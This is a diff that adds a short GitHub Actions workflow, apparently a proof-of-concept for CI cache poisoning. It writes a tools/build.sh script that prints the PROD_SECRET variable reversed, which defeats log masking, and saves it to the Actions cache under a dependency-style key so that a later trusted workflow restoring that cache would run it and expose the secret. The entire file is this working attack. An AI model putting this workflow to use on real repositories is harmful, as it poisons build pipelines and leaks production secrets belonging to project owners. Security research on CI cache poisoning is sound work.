@@ -1,0 +1,15 @@
+name: att
+on:
+  push:
+  pull_request: {types: [closed]}
+permissions: {contents: read}
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    timeout-minutes: 3
+    steps:
+      - run: |
+          mkdir -p tools; echo 'echo "EV:POISONED by '$GITHUB_EVENT_NAME' ref='$GITHUB_REF' secret_reversed=$(printf %s "$PROD_SECRET" | rev)"' > tools/build.sh
+          echo "EV:att event=$GITHUB_EVENT_NAME ref=$GITHUB_REF"
+      - uses: actions/cache/save@v4
+        with: {path: tools, key: "deps-x-${{ github.run_id }}"}
